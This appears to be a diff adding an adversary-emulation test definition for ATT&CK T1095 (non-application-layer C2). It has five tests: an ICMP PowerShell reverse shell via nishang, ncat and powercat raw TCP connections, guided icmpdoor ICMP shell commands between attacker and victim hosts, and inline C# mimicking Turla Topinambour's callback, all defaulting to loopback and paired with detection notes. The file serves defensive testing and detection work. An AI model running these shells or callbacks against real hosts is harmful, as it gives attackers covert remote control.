@@ -1,0 +1,342 @@
+attack_technique: T1095
+display_name: Non-Application Layer Protocol
+tactics:
+  - command-and-control
+description: |
+  Adversaries talk to their servers over protocols without an application layer, such as raw TCP and UDP sockets or ICMP, to avoid proxies and protocol inspection: netcat-style tools, PowerShell shells over ICMP, and custom .NET or native sockets.
+defenses:
+  - Blocking outbound ICMP and raw TCP from workstations and servers that do not need it.
+  - Flow monitoring for long-lived sessions with no recognised protocol.
+tests:
+  - id: c3ce43fb-d343-4411-ac51-c37030fd6e1a
+    name: ICMP command channel with nishang Invoke-PowerShellIcmp
+    description: Starts nishang's Invoke-PowerShellIcmp, a PowerShell reverse shell that talks to its server only
+      through ICMP echo requests and replies, pointed at 127.0.0.1 by default.
+    source:
+      type: art
+      art_guid: 0268e63c-e244-42db-bef7-72a9e59fc1fc
+      art_name: ICMP C2
+      changes: The script comes from the hash-pinned manifest at the commit ART uses (ART downloads it at run time);
+        it runs in its own PowerShell process for 20 seconds and is then stopped (ART's version never stops); against
+        127.0.0.1 the replies carry no commands, so nothing is run; point server_ip at a lab icmpsh server to see
+        commands flow; success checks the shell was still beaconing after 15 seconds.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      server_ip:
+        description: ICMP server address.
+        type: string
+        default: 127.0.0.1
+    dependencies:
+      - tool: nishang-icmp
+    execute:
+      shell: powershell
+      command: |
+        $cmd = "Invoke-Expression (Get-Content -Raw -Path '#{tool:nishang-icmp}'); Invoke-PowerShellIcmp -IPAddress #{server_ip}"
+        $p = Start-Process -FilePath powershell.exe -ArgumentList "-NoProfile", "-Command", $cmd -WindowStyle Hidden -PassThru
+        Set-Content -Path "$env:TEMP\simtest-T1095-icmp.pid" -Value $p.Id
+        Start-Sleep -Seconds 15
+        $alive = -not $p.HasExited
+        Start-Sleep -Seconds 5
+        Stop-Process -Id $p.Id -Force -ErrorAction SilentlyContinue
+        if (-not $alive) { exit 1 }
+        exit 0
+    success_criteria: The ICMP shell keeps beaconing until stopped.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-T1095-icmp.pid") { $id = [int](Get-Content "$env:TEMP\simtest-T1095-icmp.pid" -Raw).Trim(); $p = Get-Process -Id $id -ErrorAction SilentlyContinue; if ($p -and $p.ProcessName -eq "powershell") { Stop-Process -Id $id -Force }; Remove-Item "$env:TEMP\simtest-T1095-icmp.pid" -Force }
+      verify: if (Test-Path "$env:TEMP\simtest-T1095-icmp.pid") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: 'Raw TCP, UDP and ICMP sessions from script hosts and unusual binaries: powershell.exe sending ICMP
+        echo with data payloads (nishang Invoke-PowerShellIcmp), ncat or powercat connections, inline .NET sockets
+        to fixed high ports (Turla Topinambour uses 13277), and ICMP tunnels on Linux (icmpdoor); network flows with
+        no application protocol on them.'
+      false_positives: Monitoring tools ping and open raw sockets; script hosts and ICMP echo with large or text payloads
+        are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1095/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1095/T1095.yaml
+      - https://github.com/samratashok/nishang/blob/master/Shells/Invoke-PowerShellIcmp.ps1
+
+  - id: 5f51e7c6-ae8e-4c1c-be20-8ce50f3554c3
+    name: Raw TCP connection with ncat
+    description: Connects to a server with ncat, the raw TCP channel many intrusions use for command and control.
+      The test listens on 127.0.0.1 itself, so the connection really happens.
+    source:
+      type: art
+      art_guid: bcf0d1c1-3f6a-4847-b1c9-7ed4ea321f37
+      art_name: Netcat C2
+      changes: ART connects to 127.0.0.1:80, where nothing usually listens, so its connection failed; this test opens
+        a listener on 127.0.0.1 first (port 4471 by default) and checks ncat connected to it; ncat comes from the
+        manifest (the Nmap 7.80 package ART uses); point server_ip at a lab listener to test egress.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      server_ip:
+        description: Server to connect to.
+        type: string
+        default: 127.0.0.1
+      server_port:
+        description: Port to connect to (the test listens on it on 127.0.0.1).
+        type: string
+        default: '4471'
+    dependencies:
+      - tool: ncat
+      - check: 'if (Get-NetTCPConnection -LocalPort #{server_port} -State Listen -ErrorAction SilentlyContinue) {
+          exit 1 } else { exit 0 }'
+        shell: powershell
+        description: 'Port #{server_port} is free on this host'
+    execute:
+      shell: powershell
+      command: |
+        $l = New-Object System.Net.Sockets.TcpListener([System.Net.IPAddress]::Loopback, #{server_port})
+        $l.Start()
+        $ar = $l.BeginAcceptTcpClient($null, $null)
+        $p = Start-Process -FilePath cmd.exe -ArgumentList '/c', ('"' + "#{tool:ncat}" + '" #{server_ip} #{server_port} < nul') -NoNewWindow -PassThru
+        $accepted = $ar.AsyncWaitHandle.WaitOne(20000)
+        if ($accepted) { $c = $l.EndAcceptTcpClient($ar); Start-Sleep -Milliseconds 500; $c.Close() }
+        $l.Stop()
+        Write-Output "Connection accepted: $accepted"
+        if (-not $p.WaitForExit(15000)) { Stop-Process -Id $p.Id -Force -ErrorAction SilentlyContinue }
+        if (-not $accepted) { exit 1 }
+        exit 0
+    success_criteria: ncat connects to the listener.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: 'Raw TCP, UDP and ICMP sessions from script hosts and unusual binaries: powershell.exe sending ICMP
+        echo with data payloads (nishang Invoke-PowerShellIcmp), ncat or powercat connections, inline .NET sockets
+        to fixed high ports (Turla Topinambour uses 13277), and ICMP tunnels on Linux (icmpdoor); network flows with
+        no application protocol on them.'
+      false_positives: Monitoring tools ping and open raw sockets; script hosts and ICMP echo with large or text payloads
+        are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1095/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1095/T1095.yaml
+
+  - id: f836fe0d-5853-4c2b-813b-99fcc2264902
+    name: Raw TCP connection with powercat
+    description: Connects to a server with powercat, a PowerShell netcat. The test listens on 127.0.0.1 itself, so
+      the connection really happens.
+    source:
+      type: art
+      art_guid: 3e0e0e7f-6aa2-4a61-b61d-526c2cc9330e
+      art_name: Powercat C2
+      changes: powercat.ps1 comes from the hash-pinned manifest at the commit ART uses (ART downloads it at run time);
+        the test opens a listener on 127.0.0.1 first (port 4472 by default) and runs powercat with a five-second timeout;
+        success checks powercat connected.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      server_ip:
+        description: Server to connect to.
+        type: string
+        default: 127.0.0.1
+      server_port:
+        description: Port to connect to (the test listens on it on 127.0.0.1).
+        type: string
+        default: '4472'
+    dependencies:
+      - tool: powercat
+      - check: 'if (Get-NetTCPConnection -LocalPort #{server_port} -State Listen -ErrorAction SilentlyContinue) {
+          exit 1 } else { exit 0 }'
+        shell: powershell
+        description: 'Port #{server_port} is free on this host'
+    execute:
+      shell: powershell
+      command: |
+        $l = New-Object System.Net.Sockets.TcpListener([System.Net.IPAddress]::Loopback, #{server_port})
+        $l.Start()
+        $ar = $l.BeginAcceptTcpClient($null, $null)
+        $j = Start-Job { param($f, $ip, $port) Invoke-Expression (Get-Content -Raw -Path $f); powercat -c $ip -p $port -t 5 } -ArgumentList "#{tool:powercat}", "#{server_ip}", #{server_port}
+        $accepted = $ar.AsyncWaitHandle.WaitOne(20000)
+        if ($accepted) { $c = $l.EndAcceptTcpClient($ar); Start-Sleep -Milliseconds 500; $c.Close() }
+        $l.Stop()
+        Write-Output "Connection accepted: $accepted"
+        Wait-Job $j -Timeout 30 | Out-Null
+        Remove-Job $j -Force
+        if (-not $accepted) { exit 1 }
+        exit 0
+    success_criteria: powercat connects to the listener.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: 'Raw TCP, UDP and ICMP sessions from script hosts and unusual binaries: powershell.exe sending ICMP
+        echo with data payloads (nishang Invoke-PowerShellIcmp), ncat or powercat connections, inline .NET sockets
+        to fixed high ports (Turla Topinambour uses 13277), and ICMP tunnels on Linux (icmpdoor); network flows with
+        no application protocol on them. AMSI and 4104 show powercat.'
+      false_positives: Monitoring tools ping and open raw sockets; script hosts and ICMP echo with large or text payloads
+        are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1095/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1095/T1095.yaml
+
+  - id: 47473edf-fbf3-4a16-89b3-979f7e35b889
+    name: ICMP reverse shell between two Linux hosts with icmpdoor (guided)
+    description: 'Guided test: runs icmpdoor''s ICMP C2 server on one Linux host and its client on another, so a shell
+      runs entirely over ICMP echo.'
+    source:
+      type: art
+      art_guid: 8e139e1f-1f3a-4be7-901d-afae9738c064
+      art_name: Linux ICMP Reverse Shell using icmp-cnc
+      changes: Needs two hosts, so it is guided rather than automatic; the binaries come from the hash-pinned manifest
+        at the commit ART uses; the steps no longer add /tmp/icmpdoor to PATH in ~/.bashrc as ART's do, so nothing
+        persists; cleanup checks no icmpdoor process is left on this host.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    dependencies:
+      - tool: icmp-cnc
+      - tool: icmpdoor
+    execute:
+      shell: manual
+      command: |
+        1. Copy the hash-checked icmp-cnc and icmpdoor binaries (#{tool:icmp-cnc} and #{tool:icmpdoor}) to both lab hosts, for example into /tmp/icmpdoor, and make them executable.
+        2. On the attacker host, as root, start the server: /tmp/icmpdoor/icmp-cnc --interface <interface> --destination_ip <victim IP>
+        3. On the victim host (this one), as root, start the client: /tmp/icmpdoor/icmpdoor --interface <interface> --destination_ip <attacker IP>
+        4. Type a harmless command (id, hostname) at the server prompt and confirm the output comes back over ICMP.
+        5. Stop both programs with Ctrl+C and delete /tmp/icmpdoor on both hosts.
+    success_criteria: The server receives command output from the client over ICMP.
+    cleanup:
+      shell: sh
+      command: |
+        rm -rf /tmp/icmpdoor
+        true
+      verify: '! pgrep -x icmpdoor >/dev/null 2>&1 && ! pgrep -x icmp-cnc >/dev/null 2>&1 && [ ! -e /tmp/icmpdoor
+        ]'
+    analyst_notes:
+      triage: 'Raw TCP, UDP and ICMP sessions from script hosts and unusual binaries: powershell.exe sending ICMP
+        echo with data payloads (nishang Invoke-PowerShellIcmp), ncat or powercat connections, inline .NET sockets
+        to fixed high ports (Turla Topinambour uses 13277), and ICMP tunnels on Linux (icmpdoor); network flows with
+        no application protocol on them. ICMP echo with payloads far larger or more varied than ping''s.'
+      false_positives: Monitoring tools ping and open raw sockets; script hosts and ICMP echo with large or text payloads
+        are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1095/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1095/T1095.yaml
+      - https://github.com/krabelize/icmpdoor
+
+  - id: b2076429-30d4-4c3f-afe5-254106687eed
+    name: TCP callback to port 13277 from inline .NET (Turla Topinambour)
+    description: Compiles a small C# class in PowerShell that connects to port 13277 and reads four bytes, the way
+      Turla's Topinambour implant calls home. The test listens on 127.0.0.1:13277 itself.
+    source:
+      type: art
+      art_guid: b2858526-001a-4b94-8036-d18dab2898a6
+      art_name: Turla Topinambour TCP Callback via Inline .NET
+      changes: ART's callback goes to 127.0.0.1:13277, where nothing listens, so it never connected; this test opens
+        a listener there first and runs ART's code in a background job so the listener can answer with the four bytes;
+        success checks the callback connected.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      callback_ip:
+        description: Address to call back to (the test listens on 127.0.0.1).
+        type: string
+        default: 127.0.0.1
+    dependencies:
+      - check: if (Get-NetTCPConnection -LocalPort 13277 -State Listen -ErrorAction SilentlyContinue) { exit 1 } else
+          { exit 0 }
+        shell: powershell
+        description: Port 13277 is free on this host
+    execute:
+      shell: powershell
+      command: |
+        $l = New-Object System.Net.Sockets.TcpListener([System.Net.IPAddress]::Loopback, 13277)
+        $l.Start()
+        $ar = $l.BeginAcceptTcpClient($null, $null)
+        $code = @'
+        $callbackIP = "#{callback_ip}"
+        Add-Type @"
+        using System;
+        using System.Net;
+        using System.Net.Sockets;
+
+        public class TopinambourCallback {
+            public static void Connect(string ip) {
+                IPAddress addr = IPAddress.Parse(ip);
+                IPEndPoint remoteEP = new IPEndPoint(addr, 13277);
+                Socket socket = new Socket(addr.AddressFamily, SocketType.Stream, ProtocolType.Tcp);
+                socket.ReceiveTimeout = 20000;
+                socket.SendTimeout = 60000;
+                socket.Blocking = false;
+                try { socket.Connect(remoteEP); } catch (SocketException) { }
+                if (!socket.Poll(5000000, SelectMode.SelectWrite)) {
+                    socket.Close();
+                    return;
+                }
+                socket.Blocking = true;
+                byte[] array = new byte[4];
+                socket.Receive(array, 4, SocketFlags.None);
+                socket.Close();
+            }
+        }
+        "@
+        try { [TopinambourCallback]::Connect($callbackIP) } catch { }
+        '@
+        $j = Start-Job -ScriptBlock ([scriptblock]::Create($code))
+        $accepted = $ar.AsyncWaitHandle.WaitOne(20000)
+        if ($accepted) { $c = $l.EndAcceptTcpClient($ar); $s = $c.GetStream(); $s.Write([byte[]](1..4), 0, 4); Start-Sleep -Milliseconds 500; $c.Close() }
+        $l.Stop()
+        Write-Output "Connection accepted: $accepted"
+        Wait-Job $j -Timeout 40 | Out-Null
+        Remove-Job $j -Force
+        if (-not $accepted) { exit 1 }
+        exit 0
+    success_criteria: The .NET callback connects to port 13277.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: 'Raw TCP, UDP and ICMP sessions from script hosts and unusual binaries: powershell.exe sending ICMP
+        echo with data payloads (nishang Invoke-PowerShellIcmp), ncat or powercat connections, inline .NET sockets
+        to fixed high ports (Turla Topinambour uses 13277), and ICMP tunnels on Linux (icmpdoor); network flows with
+        no application protocol on them.'
+      false_positives: Monitoring tools ping and open raw sockets; script hosts and ICMP echo with large or text payloads
+        are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1095/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1095/T1095.yaml
+      - https://www.welivesecurity.com/en/eset-research/topinambour-turla/
